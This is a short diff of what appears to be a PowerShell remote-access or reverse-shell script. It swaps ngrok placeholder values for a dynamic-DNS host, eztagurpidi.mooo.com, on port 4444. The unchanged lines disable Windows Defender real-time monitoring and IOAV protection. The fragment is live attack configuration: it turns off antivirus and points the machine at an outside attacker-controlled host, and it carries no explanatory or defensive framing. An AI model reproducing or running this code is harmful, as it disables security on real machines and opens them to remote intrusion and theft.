@@ -1,5 +1,5 @@
-$ngrokHost = "0.tcp.ngrok.io"   # FILL: from `ngrok tcp 4444` output
-[int]$ngrokPort = 12345          # FILL: from ngrok output
+$ngrokHost = "eztagurpidi.mooo.com"  
+[int]$ngrokPort = 4444        
 
 Set-MpPreference -DisableRealtimeMonitoring $true `
                  -DisableIOAVProtection     $true `
